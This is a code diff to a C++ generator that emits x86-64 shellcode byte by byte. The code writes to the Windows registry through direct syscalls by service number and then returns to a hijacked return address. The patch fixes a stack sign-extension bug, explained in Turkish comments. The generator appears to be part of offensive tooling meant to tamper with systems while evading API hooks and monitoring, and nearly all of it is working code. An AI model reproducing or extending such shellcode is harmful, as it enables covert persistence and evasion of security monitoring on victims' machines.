@@ -46,9 +46,12 @@ inline std::vector<uint8_t> regshell_code(uint32_t ssnOpenKey, uint32_t ssnSetVa
         e("\x48\x8D\x05", 3); *mark = c.size(); u32(0);
     };
     // ---- prologue: parite + yerel alan
+    // D11-a düzeltmesi: imm8 İŞARET-uzatılır (0xB8 = -72 → rsp ARTARDI!). Yerel
+    // alan 0xB8 bayt > int8 üst sınırı (0x7F) → imm32 formu kullanılır:
+    // sub rsp, imm32 = 48 81 EC <imm32> (7 bayt, işaret-sız net etki).
     e("\x53", 1);                          // push rbx
     e("\x55", 1);                          // push rbp
-    e("\x48\x83\xEC\xB8", 4);              // sub rsp, 0xB8
+    e("\x48\x81\xEC\xB8\x00\x00\x00", 7);  // sub rsp, 0xB8 (imm32 — işaret tuzağı kapalı)
     // ---- path UNICODE_STRING @ [rsp+0x60]
     lea_rax_rip(dispPathPos);              // lea rax, [rip+pathData]
     e("\x48\x89\x44\x24\x68", 5);          // mov [rsp+0x68], rax (US.Buffer)
@@ -97,7 +100,7 @@ inline std::vector<uint8_t> regshell_code(uint32_t ssnOpenKey, uint32_t ssnSetVa
     e("\x0F\x05", 2);                       // syscall
     // ---- epilogue (yığın paritesi geri; ret = özgün dönüş adresine)
     *epiloguePos = c.size();
-    e("\x48\x83\xC4\xB8", 4);               // add rsp, 0xB8
+    e("\x48\x81\xC4\xB8\x00\x00\x00", 7);  // add rsp, 0xB8 (imm32 — prologue eşiti)
     e("\x5D", 1);                           // pop rbp
     e("\x5B", 1);                           // pop rbx
     e("\xC3", 1);                           // ret
